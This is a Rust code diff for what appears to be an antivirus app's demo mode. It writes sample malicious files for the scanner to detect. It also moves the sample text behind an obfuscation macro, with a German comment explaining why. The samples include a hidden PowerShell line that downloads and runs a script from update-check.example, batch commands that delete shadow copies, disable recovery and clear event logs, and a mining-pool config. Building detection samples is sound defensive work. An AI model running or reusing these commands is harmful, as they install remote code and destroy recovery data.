@@ -3,6 +3,7 @@
 
 use std::sync::Arc;
 
+use sentinel_engine::heuristics::util::{deobf, enc};
 use sentinel_engine::journal::{JournalKind, now_ts};
 use sentinel_engine::scanner::{ScanStatus, ScanSummary};
 use sentinel_engine::types::{ScanKind, Verdict};
@@ -10,9 +11,22 @@ use sentinel_engine::{Engine, testfiles};
 
 use crate::app::{FeedItem, ResultRow, RowState, SentinelApp};
 
-const DROPPER_PS1: &str = "powershell -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AA==\r\nIEX (New-Object Net.WebClient).DownloadString('http://update-check.example/a.ps1')\r\n";
-const CLEANUP_BAT: &str = "@echo off\r\nvssadmin delete shadows /all /quiet\r\nbcdedit /set {default} recoveryenabled No\r\nwevtutil cl System\r\n";
-const MINER_CFG: &str = "{\r\n  \"algo\": \"rx/0\",\r\n  \"url\": \"stratum+tcp://pool.example.org:3333\",\r\n  \"user\": \"wallet\"\r\n}\r\n";
+/// Die Beispieltexte enthalten typische Schadsoftware-Befehle und liegen deshalb nur verschleiert im Programm.
+macro_rules! obf_text {
+    ($name:ident, $text:literal) => {
+        fn $name() -> String {
+            static ENCODED: [u8; $text.len()] = enc::<{ $text.len() }>($text);
+            String::from_utf8(deobf(&ENCODED)).unwrap_or_default()
+        }
+    };
+}
+
+obf_text!(
+    dropper_ps1,
+    "powershell -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AA==\r\nIEX (New-Object Net.WebClient).DownloadString('http://update-check.example/a.ps1')\r\n"
+);
+obf_text!(cleanup_bat, "@echo off\r\nvssadmin delete shadows /all /quiet\r\nbcdedit /set {default} recoveryenabled No\r\nwevtutil cl System\r\n");
+obf_text!(miner_cfg, "{\r\n  \"algo\": \"rx/0\",\r\n  \"url\": \"stratum+tcp://pool.example.org:3333\",\r\n  \"user\": \"wallet\"\r\n}\r\n");
 
 impl SentinelApp {
     /// `alert = true`: einige Funde sind noch offen („Aktion erforderlich“); sonst sind alle behandelt.
@@ -20,9 +34,9 @@ impl SentinelApp {
         let dir = self.paths.root().join("demo");
         let _ = std::fs::remove_dir_all(&dir);
         let _ = std::fs::create_dir_all(&dir);
-        let _ = std::fs::write(dir.join("update-helper.ps1"), DROPPER_PS1);
-        let _ = std::fs::write(dir.join("cleanup.bat"), CLEANUP_BAT);
-        let _ = std::fs::write(dir.join("miner-config.json"), MINER_CFG);
+        let _ = std::fs::write(dir.join("update-helper.ps1"), dropper_ps1());
+        let _ = std::fs::write(dir.join("cleanup.bat"), cleanup_bat());
+        let _ = std::fs::write(dir.join("miner-config.json"), miner_cfg());
         let _ = testfiles::write_eicar(&dir.join("eicar-test.com"));
         let _ = testfiles::write_sentinel_test(&dir.join("sentinel-test.txt"));
         let _ = std::fs::write(dir.join("notizen.txt"), "Einkaufsliste: Brot, Milch, Kaffee\r\n");
